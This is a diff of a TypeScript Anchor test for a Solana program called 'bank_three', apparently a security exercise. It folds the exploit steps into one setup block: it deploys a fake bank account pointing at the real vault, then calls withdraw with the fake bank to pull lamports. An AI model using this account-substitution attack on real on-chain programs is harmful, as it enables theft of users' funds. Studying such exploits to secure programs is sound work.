@@ -11,20 +11,10 @@ describe("bank_three", () => {
   anchor.setProvider(provider);
 
   const program = anchor.workspace.BankThree as Program<BankThree>;
-  const programFakeBank = anchor.workspace.FakeBank as Program<FakeBank>;
+  const exploitProgram = anchor.workspace.FakeBank as Program<FakeBank>;
 
   const authority = new anchor.web3.Keypair();
   const amount = 1_000_000; // 1million lamports
-
-  const [vault] = anchor.web3.PublicKey.findProgramAddressSync(
-    [Buffer.from("vault")],
-    program.programId
-  );
-
-  const [fakeBank] = anchor.web3.PublicKey.findProgramAddressSync(
-    [Buffer.from("bank")],
-    programFakeBank.programId
-  );
 
   before(async () => {
     const transferAmount = 1 * anchor.web3.LAMPORTS_PER_SOL;
@@ -51,42 +41,48 @@ describe("bank_three", () => {
       { commitment: "confirmed" }
     );
     console.log("Your transaction signature", transactionSignature);
-  });
 
-  it("Create Fake Bank", async () => {
-    const transaction = await programFakeBank.methods
+    const [vault] = anchor.web3.PublicKey.findProgramAddressSync(
+      [Buffer.from("vault")],
+      program.programId
+    );
+
+    const [fakeBank] = anchor.web3.PublicKey.findProgramAddressSync(
+      [Buffer.from("bank")],
+      exploitProgram.programId
+    );
+
+    const fakeBankTx = await exploitProgram.methods
       .initialize(vault)
       .accounts({ fakeAuthority: wallet.publicKey })
       .transaction();
 
-    const transactionSignature = await anchor.web3.sendAndConfirmTransaction(
+    const fakeBankInitializeSignature = await anchor.web3.sendAndConfirmTransaction(
       connection,
-      transaction,
+      fakeBankTx,
       [wallet.payer],
       { commitment: "confirmed" }
     );
 
-    console.log("Your transaction signature", transactionSignature);
-  });
+    console.log("Your transaction signature", fakeBankInitializeSignature);
 
-  it("Withdraw from Bank", async () => {
     const walletInitialBalance = await connection.getBalance(wallet.publicKey, {
       commitment: "confirmed",
     });
 
-    const transaction = await program.methods
+    const exploitTransaction = await program.methods
       .withdraw(new anchor.BN(amount))
-      .accounts({ authority: wallet.publicKey, bank: fakeBank })
+      .accounts({ authority: wallet.publicKey, bank: fakeBank })  // ->
       .transaction();
 
-    const transactionSignature = await anchor.web3.sendAndConfirmTransaction(
+    const exploitTransactionSignature = await anchor.web3.sendAndConfirmTransaction(
       connection,
-      transaction,
+      exploitTransaction,
       [wallet.payer],
       { commitment: "confirmed" }
     );
 
-    console.log("Your transaction signature", transactionSignature);
+    console.log("Your transaction signature", exploitTransactionSignature);
 
     const walletFinalBalance = await connection.getBalance(wallet.publicKey, {
       commitment: "confirmed",
